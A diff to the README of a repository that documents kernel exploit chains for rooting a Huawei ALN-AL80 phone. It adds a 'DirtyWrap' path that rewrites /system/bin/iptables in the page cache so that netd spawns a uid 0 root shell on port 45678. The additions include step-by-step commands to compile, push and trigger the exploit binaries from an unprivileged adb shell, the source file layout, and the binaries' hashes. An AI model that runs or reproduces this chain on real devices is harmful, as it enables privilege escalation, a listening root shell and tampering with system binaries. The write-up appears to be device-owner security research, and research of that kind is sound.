@@ -1,4 +1,4 @@
-# ALN-AL80 · TimerRoot → BakaSU root → Shizuku as root
+# ALN-AL80 · TimerRoot → BakaSU root → Shizuku as root（+ DirtyWrap → netd root shell）
 
 A detailed, reproducible write-up of a kernel exploit → root hand-off chain on a
 **HUAWEI ALN-AL80** (HarmonyOS 4.2.0.226, Android 12, kernel 5.10.43, locked
@@ -8,6 +8,14 @@ Everything here was executed and verified on a real device between
 2026-12-20 and 2026-12-21 (Asia/Shanghai). All kernel-side changes are
 **memory-only and vanish on reboot**; this is not a persistent unlock.
 
+Two independent root paths are documented:
+
+- **DirtyWrap (CVE-2026-145930)** page-cache write → patched `/system/bin/iptables` →
+  netd re-forks it → **uid 0, `u:r:netd:s0` root shell on 127.0.0.1:45678** →
+  `docs/09-dirtywrap-netd-root.md`
+- **TimerRoot (CVE-2026-98260)** kernel 8-byte write → AVC poisoning → BakaSU LKM → `su` →
+  **Shizuku server as root** → `docs/02` … `docs/06`
+
 ---
 
 ## 结果一览（TL;DR）
@@ -15,6 +23,7 @@ Everything here was executed and verified on a real device between
 | 阶段 | 状态 | 证据 |
 |---|---|---|
 | DirtyWrap (CVE-2026-145930) → init 域页缓存写、打开 ftrace 事件 / kmsg→trace 桥 | ✅ | `dwpo_exp` / `dwtrace_exp` / `dwbridge_exp` 稳定运行 |
+| **DirtyWrap (CVE-2026-145930) → 改 `/system/bin/iptables` 页缓存 → netd 域 root shell（127.0.0.1:45678）** | ✅ | `docs/09-dirtywrap-netd-root.md`：`Uid: 0 0 0 0; CapEff: 0x74ef; CTX=u:r:netd:s0`（Enforcing） |
 | TimerRoot (CVE-2026-98260) → 内核 8 字节写原语（零写 / 指针写 / avc 节点下毒） | ✅ | `logs/timer_run18.log` |
 | 拿到 uid=0 的进程（DAC root，shell 域） | ✅ | `logs/timer_run18.log`：`uid=0(root) gid=2000(shell) … u:r:shell:s0 ROOT_SHELL_OK` |
 | 加载 BakaSU ALN 专用 v7 内核模块（`borrowed_policy=1 allow_shell=1`） | ✅ | `logs/timer_bk6.log`：`MODULE LOADED (rc=0)`，`/proc/modules`: `kernelsu … Live (OE)` |
@@ -45,14 +54,16 @@ Everything here was executed and verified on a real device between
 │   ├── 05-shizuku-root.md        ← 以 root 启动 Shizuku 的完整步骤与验证（含日志）
 │   ├── 06-reproduce.md           ← 从头复现的完整命令
 │   ├── 07-constants.md           ← 地址 / 偏移 / 结构 / 常量
-│   └── 08-limits-and-next.md     ← 权限矩阵、做不到的事、后续路线
+│   ├── 08-limits-and-next.md     ← 权限矩阵、做不到的事、后续路线
+│   └── 09-dirtywrap-netd-root.md ← DirtyWrap 页缓存写 → netd 域 uid 0 root shell（45678）
 ├── src/
 │   ├── timer.c                   ← TimerRoot exploit 源码（plant 原语 + modtest 流程）
 │   ├── kbuilds.h                 ← 内核 profile 注册表
 │   ├── kbuilds/5.10.43-aln.h     ← ALN 5.10.43 的 profile 常量
 │   ├── ko_syms.inc               ← 261 个内核符号静态地址（喂给 ko 重定位）
 │   ├── ksuprobe.c                ← 最小 KSU ioctl 探针（GET_INFO / GET_MANAGER_APPID…）
-│   └── ksumgr.c                  ← manager 链表 / dynamic-manager ioctl 探针
+│   ├── ksumgr.c                  ← manager 链表 / dynamic-manager ioctl 探针
+│   └── dirtywrap/                ← DirtyWrap 5.10.43 适配：dirtywrap_510.c / dw_stage0.c / netd_payload.h / build.sh
 ├── tools/
 │   ├── patch_bakasu_ko.py        ← 对 bakasu-custom.ko 打二进制补丁（可复现同 md5）
 │   ├── koelf.py                  ← 小型 ELF/重定位解析库（patch 脚本用）
@@ -65,7 +76,9 @@ Everything here was executed and verified on a real device between
     ├── timer_bk11.log            ← manager stub ko 加载成功
     ├── shizuku_starter.log       ← Shizuku starter 输出（bk11）
     ├── shizuku_logcat_tail.log   ← logcat: Shizuku 连接 Manager / 应用
-    └── shizuku_bk17.txt          ← bk17：shizuku_server 的 Uid/CapEff/Seccomp
+    ├── shizuku_bk17.txt          ← bk17：shizuku_server 的 Uid/CapEff/Seccomp
+    ├── dirtywrap_kernel_evidence.txt  ← DirtyWrap：boot.img 反汇编证据（kTLS、sk_msg、缺修复）
+    └── dirtywrap_qemu_test.log        ← DirtyWrap：QEMU 主线 5.10.43 上 dirtywrap_510 demo 自检
 ```
 
 ---
@@ -119,6 +132,27 @@ KO=./bakasu_aln_mgr.ko bash tools/run_flow.sh
 
 ---
 
+## DirtyWrap 路线快速开始（详见 `docs/09-dirtywrap-netd-root.md`）
+
+```sh
+# 编译（aarch64 静态）
+cd src/dirtywrap
+aarch64-linux-gnu-gcc -O2 -static -s -Wall -Wextra -o dirtywrap_510 dirtywrap_510.c
+aarch64-linux-gnu-gcc -O2 -static -s -o dw_stage0 dw_stage0.c
+
+# 推设备（普通 adb shell 即可，不需要 root）
+adb push dirtywrap_510 dw_stage0 /data/local/tmp/ && adb shell chmod 755 /data/local/tmp/dirtywrap_510 /data/local/tmp/dw_stage0
+
+# 可选自检 + 拿 netd 域 uid 0 root shell（127.0.0.1:45678）
+adb shell /data/local/tmp/dirtywrap_510 check
+adb shell /data/local/tmp/dw_stage0 stage0
+adb shell /data/local/tmp/dw_stage0 trigger
+adb shell /data/local/tmp/dw_stage0 shell id     # Uid 0 0 0 0 ; CapEff 0x74ef ; CTX=u:r:netd:s0
+adb shell /data/local/tmp/dw_stage0 restore      # 写回原始页缓存（或重启）
+```
+
+---
+
 ## 文件哈希
 
 | 文件 | size | md5 |
@@ -130,6 +164,8 @@ KO=./bakasu_aln_mgr.ko bash tools/run_flow.sh
 | `bakasu_aln_app.ko`（+ domain=untrusted_app + fsuid 10212，实验） | 420240 | `3d9e5075a0d0925f0ed69aaf0d11cdfd` |
 | `libshizuku.so`（Shizuku APK 内 `lib/arm64/libshizuku.so`） | 16680 | `24cfabcfe55e665fecae845bccde7111` |
 | `timer_dev`（含本仓库 `src/timer.c`） | 942024 | `0518f003e34df97de83ff8ab9d832415` |
+| `dirtywrap_510`（`src/dirtywrap/` 编译产物） | 663464 | `1f03323ffff0dc355b7b188581c89590` |
+| `dw_stage0`（`src/dirtywrap/` 编译产物） | 729016 | `ddfcba55c5a0fcd870147415c20f65b1` |
 
 `bakasu_aln_mgr.ko` 可由 `tools/patch_bakasu_ko.py` 从上游 `bakasu-custom.ko`
 逐字节复现（脚本校验 md5）。
